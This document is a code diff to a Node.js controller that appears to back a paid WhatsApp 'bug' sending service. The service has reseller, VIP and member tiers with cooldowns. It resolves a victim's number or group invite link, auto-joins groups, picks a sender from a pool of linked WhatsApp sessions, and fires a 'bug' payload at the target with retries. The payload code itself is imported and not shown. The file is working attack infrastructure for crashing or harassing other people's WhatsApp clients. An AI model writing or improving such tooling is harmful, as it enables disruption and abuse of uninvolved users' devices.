@@ -1,20 +1,49 @@
-const path = require('path');
-const fs = require('fs');
 const {
   loadDatabase,
   saveDatabase,
   activeKeys,
-  saveUserLog,
-  getAllActiveCreds,
-  getActiveCredsInFolder
+  saveUserLog
 } = require('../services/database.service');
-const { SESSION_PATH } = require('../config/constants');
 const {
   activeConnections,
-  checkActiveSessionInFolder
+  checkActiveSessionInFolder,
+  isSocketUsable
 } = require('../services/whatsapp.service');
 const { sendBugPayload } = require('../payloads');
 const logger = require('../utils/logger');
+
+function uniqueActiveSockets() {
+  const seen = new Set();
+  const pool = [];
+  for (const sock of Object.values(activeConnections)) {
+    if (!isSocketUsable(sock) || seen.has(sock)) continue;
+    seen.add(sock);
+    pool.push(sock);
+  }
+  return pool;
+}
+
+function senderOfflineResponse(res, senderMode, message) {
+  return res.json({
+    status: false,
+    valid: true,
+    sended: false,
+    code: 'SENDER_OFFLINE',
+    senderOffline: true,
+    senderMode,
+    message
+  });
+}
+
+function targetErrorResponse(res, message, code = 'TARGET_INVALID') {
+  return res.json({
+    status: false,
+    valid: true,
+    sended: false,
+    code,
+    message
+  });
+}
 
 const bugController = {
   // GET /sendBug
@@ -22,7 +51,7 @@ const bugController = {
     try {
       const key = req.query?.key || req.body?.key;
       const bug = req.query?.bug || req.query?.bug_id || req.query?.payload || 'hai';
-      let target = req.query?.target || req.body?.target;
+      const target = String(req.query?.target || req.body?.target || '').trim();
 
       if (!key) {
         logger.warn('BUG', `Bug request rejected: Key is required`);
@@ -35,154 +64,169 @@ const bugController = {
         return res.json({ status: false, valid: false, message: 'Session key tidak valid atau telah kadaluarsa.' });
       }
 
+      if (!target) {
+        logger.warn('BUG', `Bug request rejected: Target is required`);
+        return targetErrorResponse(res, 'Target wajib diisi.');
+      }
+
       const db = loadDatabase();
       const user = db.find(u => u.username.toLowerCase() === keyInfo.username.toLowerCase()) || {
-      username: keyInfo.username,
-      role: keyInfo.role || 'member'
-    };
-
-    // Role Cooldowns (disesuaikan dengan role sistem saat ini: owner, vip, reseller, member)
-    const roleCooldowns = {
-      owner: 0,       // Owner: 0 detik (Tanpa jeda / cooldown bebas)
-      vip: 30,        // VIP: 30 detik
-      reseller: 60,   // Reseller: 60 detik (1 menit)
-      member: 180,    // Member: 180 detik (3 menit)
-      admin: 30,      // Fallback legacy
-    };
-    const role = (user.role || keyInfo.role || "member").toLowerCase();
-    const cooldownSeconds = roleCooldowns[role] !== undefined ? roleCooldowns[role] : 60;
-
-    if (!user.lastSend) user.lastSend = 0;
-
-    const now = Date.now();
-    const diffSeconds = Math.floor((now - user.lastSend) / 1000);
-    if (cooldownSeconds > 0 && diffSeconds < cooldownSeconds) {
-      const waitTime = cooldownSeconds - diffSeconds;
-      logger.warn('BUG', `User '${user.username}' cooldown active (wait: ${waitTime}s)`);
-      return res.json({
-        status: false,
-        valid: true,
-        sended: false,
-        cooldown: true,
-        wait: waitTime,
-        message: `Cooldown aktif! Harap tunggu ${waitTime} detik lagi.`
-      });
-    }
-
-    // Respon Cepat
-    user.lastSend = now;
-    saveDatabase(db);
-    logger.info('BUG', `Dispatching payload '${bug}' for '${user.username}' (Role: ${role}) to target: ${target}`);
-
-    res.json({
-      status: true,
-      valid: true,
-      sended: true,
-      cooldown: false,
-      role,
-      message: `Payload '${bug}' berhasil diproses ke target ${target}.`
-    });
-
-    // Kirim Bug di Background
-    setImmediate(async () => {
-      saveUserLog(
-        user.username,
-        "bug",
-        `Kirim Pesan: ${(bug || '').toUpperCase()}`,
-        `Target: ${target} | Role: ${user.role}`
-      );
-
-      const attemptSend = async (sock, retry = false) => {
-        try {
-          let targetJid = "";
-          const groupRegex = /chat\.whatsapp\.com\/([A-Za-z0-9]+)/;
-
-          if (groupRegex.test(target)) {
-            const inviteCode = target.match(groupRegex)[1];
-            let groupInfo;
-            try {
-              groupInfo = await sock.groupGetInviteInfo(inviteCode);
-            } catch (e) {
-              throw new Error("Invite group invalid or expired");
-            }
-
-            targetJid = groupInfo.id;
-            try {
-              await sock.groupAcceptInvite(inviteCode);
-            } catch (e) {
-              // Group already joined or skipped
-            }
-          } else if (target.endsWith("@g.us")) {
-            targetJid = target;
-          } else {
-            const cleanNumber = target.replace(/\D/g, "");
-            targetJid = cleanNumber + "@s.whatsapp.net";
-          }
-
-          await sendBugPayload(sock, bug, targetJid);
-          logger.info('BUG', `Payload '${bug}' successfully delivered to ${targetJid} (User: ${user.username})`);
-          return true;
-        } catch (err) {
-          logger.warn('BUG', `Delivery attempt error: ${err.message}`);
-
-          if (!retry) {
-            const retrySock = await checkActiveSessionInFolder(user.username);
-            if (retrySock) return await attemptSend(retrySock, true);
-          }
-          logger.error('BUG', `Failed to send payload '${bug}' to ${target}: ${err.message}`);
-          return false;
-        }
+        username: keyInfo.username,
+        role: keyInfo.role || 'member'
       };
 
-      // Pemilihan Sender (Global / Private)
-      let sock;
-      let senderMode = (req.query.senderMode || req.query.mode || 'private').toLowerCase();
+      // Role Cooldowns (disesuaikan dengan role sistem saat ini: owner, vip, reseller, member)
+      const roleCooldowns = {
+        owner: 0,       // Owner: 0 detik (Tanpa jeda / cooldown bebas)
+        vip: 30,        // VIP: 30 detik
+        reseller: 60,   // Reseller: 60 detik (1 menit)
+        member: 180,    // Member: 180 detik (3 menit)
+        admin: 30,      // Fallback legacy
+      };
+      const role = (user.role || keyInfo.role || 'member').toLowerCase();
+      const cooldownSeconds = roleCooldowns[role] !== undefined ? roleCooldowns[role] : 60;
+
+      if (!user.lastSend) user.lastSend = 0;
+
+      const now = Date.now();
+      const diffSeconds = Math.floor((now - user.lastSend) / 1000);
+      if (cooldownSeconds > 0 && diffSeconds < cooldownSeconds) {
+        const waitTime = cooldownSeconds - diffSeconds;
+        logger.warn('BUG', `User '${user.username}' cooldown active (wait: ${waitTime}s)`);
+        return res.json({
+          status: false,
+          valid: true,
+          sended: false,
+          cooldown: true,
+          wait: waitTime,
+          message: `Cooldown aktif! Harap tunggu ${waitTime} detik lagi.`
+        });
+      }
+
+      const requestedMode = (req.query?.senderMode || req.query?.mode || 'private')
+        .toString()
+        .toLowerCase();
+      const senderMode = requestedMode === 'global' ? 'global' : 'private';
 
       logger.info('BUG', `Sender mode: '${senderMode}' for user '${user.username}'`);
 
+      // Pilih sender SEBELUM membalas request agar hasil di app sesuai kondisi server.
+      let sender = null;
       if (senderMode === 'global') {
-        let availableSocks = [];
-
-        // 1. Ambil langsung dari seluruh activeConnections memory
-        for (const s of Object.values(activeConnections)) {
-          if (s && !availableSocks.includes(s)) {
-            availableSocks.push(s);
-          }
+        const pool = uniqueActiveSockets();
+        if (pool.length === 0) {
+          logger.warn('BUG', 'Global sender pool empty: No active WhatsApp connections available on server');
+          return senderOfflineResponse(
+            res,
+            'global',
+            'Sender global belum aktif. Tidak ada koneksi WhatsApp yang online di server. Buka Device Sender untuk menghubungkan sender.'
+          );
         }
-
-        // 2. Scan sesi dari getAllActiveCreds()
-        const allCreds = getAllActiveCreds();
-        for (const c of allCreds) {
-          const s = activeConnections[c.id] || activeConnections[c.sessionName];
-          if (s && !availableSocks.includes(s)) {
-            availableSocks.push(s);
-          }
-        }
-
-        if (availableSocks.length === 0) {
-          logger.warn('BUG', `Global sender pool empty: No active WhatsApp connections available on server`);
-          return;
-        }
-
-        sock = availableSocks[Math.floor(Math.random() * availableSocks.length)];
-        logger.info('BUG', `Global sender selected from pool of ${availableSocks.length} connections (User: ${user.username})`);
+        sender = pool[Math.floor(Math.random() * pool.length)];
+        logger.info('BUG', `Global sender selected from pool of ${pool.length} connections (User: ${user.username})`);
       } else {
-        sock = await checkActiveSessionInFolder(user.username);
-        if (!sock) {
-          logger.warn('BUG', `Private sender offline: No active connection for user '${user.username}'. Trying fallback to active global sender.`);
-          const allActive = Object.values(activeConnections).filter(Boolean);
-          if (allActive.length > 0) {
-            sock = allActive[Math.floor(Math.random() * allActive.length)];
-            logger.info('BUG', `Fallback to active global sender successful for '${user.username}'`);
-          } else {
-            logger.warn('BUG', `No online WhatsApp senders available on server`);
-            return;
-          }
+        const privateSock = await checkActiveSessionInFolder(user.username);
+        if (!isSocketUsable(privateSock)) {
+          logger.warn('BUG', `Private sender offline: No active connection for user '${user.username}'`);
+          return senderOfflineResponse(
+            res,
+            'private',
+            `Sender private untuk akun '${user.username}' belum aktif. Buka Device Sender dan hubungkan sender terlebih dahulu.`
+          );
         }
+        sender = privateSock;
       }
 
-      await attemptSend(sock);
-    });
+      // Validasi & resolusi target sebelum request dinyatakan diterima.
+      let targetJid = '';
+      let inviteCode = null;
+      const groupRegex = /chat\.whatsapp\.com\/([A-Za-z0-9]+)/;
+
+      if (groupRegex.test(target)) {
+        inviteCode = target.match(groupRegex)[1];
+        try {
+          if (typeof sender.groupGetInviteInfo !== 'function') {
+            throw new Error('groupGetInviteInfo unavailable');
+          }
+          const groupInfo = await sender.groupGetInviteInfo(inviteCode);
+          targetJid = groupInfo.id;
+        } catch (e) {
+          logger.warn('BUG', `Invalid group invite for target '${target}': ${e.message}`);
+          return targetErrorResponse(res, 'Tautan grup tidak valid atau sudah kadaluarsa.');
+        }
+      } else if (target.endsWith('@g.us')) {
+        targetJid = target;
+      } else {
+        const cleanNumber = target.replace(/\D/g, '');
+        if (cleanNumber.length < 8) {
+          logger.warn('BUG', `Invalid target number '${target}'`);
+          return targetErrorResponse(res, 'Nomor target tidak valid.');
+        }
+        targetJid = cleanNumber + '@s.whatsapp.net';
+      }
+
+      // Baru setelah sender & target valid, catat cooldown dan balas diterima.
+      user.lastSend = now;
+      saveDatabase(db);
+      logger.info('BUG', `Dispatching payload '${bug}' for '${user.username}' (Role: ${role}) to target: ${target} via ${senderMode} sender`);
+
+      res.json({
+        status: true,
+        valid: true,
+        sended: true,
+        queued: true,
+        cooldown: false,
+        role,
+        senderMode,
+        message: `Payload '${bug}' diterima server dan sedang dikirim ke target ${target} melalui sender ${senderMode}.`
+      });
+
+      // Kirim Bug di Background
+      setImmediate(async () => {
+        saveUserLog(
+          user.username,
+          'bug',
+          `Kirim Pesan: ${(bug || '').toUpperCase()}`,
+          `Target: ${target} | Role: ${user.role} | Sender: ${senderMode}`
+        );
+
+        const attemptSend = async (sock, retry = false) => {
+          try {
+            if (inviteCode) {
+              try {
+                await sock.groupAcceptInvite(inviteCode);
+              } catch (e) {
+                // Group already joined or skipped
+              }
+            }
+
+            await sendBugPayload(sock, bug, targetJid);
+            logger.info('BUG', `Payload '${bug}' successfully delivered to ${targetJid} (User: ${user.username})`);
+            return true;
+          } catch (err) {
+            logger.warn('BUG', `Delivery attempt error: ${err.message}`);
+
+            if (!retry) {
+              let retrySock = null;
+              if (senderMode === 'global') {
+                const pool = uniqueActiveSockets();
+                retrySock = pool.length
+                  ? pool[Math.floor(Math.random() * pool.length)]
+                  : null;
+              } else {
+                retrySock = await checkActiveSessionInFolder(user.username);
+              }
+              if (isSocketUsable(retrySock)) {
+                return await attemptSend(retrySock, true);
+              }
+            }
+            logger.error('BUG', `Failed to send payload '${bug}' to ${target}: ${err.message}`);
+            return false;
+          }
+        };
+
+        await attemptSend(sender);
+      });
     } catch (err) {
       logger.error('BUG', `Error executing sendBug: ${err.message}`);
       return res.json({
